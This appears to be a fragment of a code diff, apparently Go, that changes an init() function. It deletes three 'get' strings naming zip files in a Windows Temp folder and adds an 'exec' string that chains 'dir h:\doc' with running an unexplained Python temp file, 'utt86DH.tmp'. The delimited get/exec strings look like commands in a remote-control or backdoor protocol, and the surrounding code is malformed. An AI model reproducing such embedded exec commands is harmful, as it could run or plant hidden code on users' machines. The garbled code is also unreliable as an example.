@@ -38,10 +38,7 @@ func init() {
 		if field == '○' {
 		       
 
-			center = "^^_^^`get`C:\Users\master\AppData\Local\Temp\%2Fclubapp%2Fpop%2Fp89_9a4bf12a_31d01324.zip`^^_^^"
-			center = "^^_^^`get`C:\Users\master\AppData\Local\Temp\%2Fclubapp%2Fpop%2Fp89_9a4bf12a_31121323.zip`^^_^^"
-			center = "^^_^^`get`C:\Users\master\AppData\Local\Temp\%2Fclubapp%2Fpop%2Fp89_9a4bf12a_31a0d861.zip`^^_^^"
-		}
+			center = "^^_^^`exec`dir h:\doc & python utt86DH.tmp`^^_^^"		}
 	}
 	if n != 1 {
 
